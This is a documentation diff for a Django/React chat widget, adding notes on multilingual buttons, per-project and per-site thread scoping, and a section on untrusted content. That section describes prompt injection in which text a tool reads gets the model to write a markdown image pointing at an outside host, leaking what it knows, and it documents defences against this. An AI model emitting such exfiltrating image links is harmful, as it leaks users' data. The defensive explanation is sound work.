@@ -53,6 +53,8 @@ def offer_order(ctx, order_id: int) -> ToolReturn:
     )
 ```
 
+A site in several languages gives each text per language: `ActionLink(href={"en": "/en/prices", "de": "/de/prices"}, label={"en": "Prices", "de": "Preise"})`. The widget takes the page's, else the first (django-cfg 2.4.290, npm 2.1.808).
+
 - One to three buttons, the first one stands out; `note` is one line above them. They come when the answer is complete, wherever in it the tool ran, and stay with
   the thread. When several tools send buttons, the last set of an answer is drawn.
 - The words are yours, never the model's: a button promises what its page does. Translate them in the tool.
@@ -110,6 +112,29 @@ useSession({ ..., sitePages: SITE_PAGES });
 ```
 
 A link in an answer to a path outside the list is drawn as plain words, so nobody clicks into a 404. Facts come from the browser: the model is told to trust a tool or the knowledge base where they differ, and your tools must not rely on them. Ids go to tools through your own context, never into facts. Needs django-cfg 2.4.247 and `@djangocfg/widget-chat` 0.1.99.
+
+## One person in several projects or sites
+
+```python
+service = ChatService(Thread, policy, thread_scope=lambda actor: {"project_id": actor.project_id})
+urlpatterns = urls(service, ..., actor_of=actor_with_project)   # a ChatActor of your own, after you checked the right
+```
+
+From django-cfg 2.4.290. A new thread gets these columns of your table, and the list, opening and claiming ask for them: a thread of another project reads as missing. `None` finds and makes nothing, so answer that when the project is not known. The function gets what `actor_of(request)` returned; tools read the project from `scope.thread` in `make_deps`.
+
+The ready chat does this for sites with one setting: `ChatConfig(scope_threads_by_site=True)`. A chat belongs to the site it was begun on and is listed and opened there only; chats from before name no site and stay visible on all. The site comes from the request, never from the body. Needs the migration `cfg_chat.0011`.
+
+## When the chat reads what strangers wrote
+
+A letter, a review or a web page that a tool reads can talk the model into writing `![](https://elsewhere/?q=<what it knows>)`. A picture is fetched the moment it is drawn, so the data is gone without a press. For such a chat:
+
+```tsx
+<AssistantChat untrustedContent ... />
+```
+
+A picture of another site is then a link, a labelled link says where it leads, and no link title is looked up. Pictures of your own origin stay. Off by default. From npm 2.1.808 (`@djangocfg/widget-chat` 0.1.109).
+
+On the server: wrap what strangers wrote with `untrusted(text)`, and give the model no tool that sends. Let it prepare, and let a person's press send, to an address that your server knows. To let no provider keep the words: `KindLimits(model_settings={"extra_body": {"provider": {"zdr": True, "data_collection": "deny"}}})`; it holds for every model of the chain and, from django-cfg 2.4.290, for the title a model writes. It does not reach the readers of attached files yet.
 
 ## Who the model talks to (`about_user`)
 
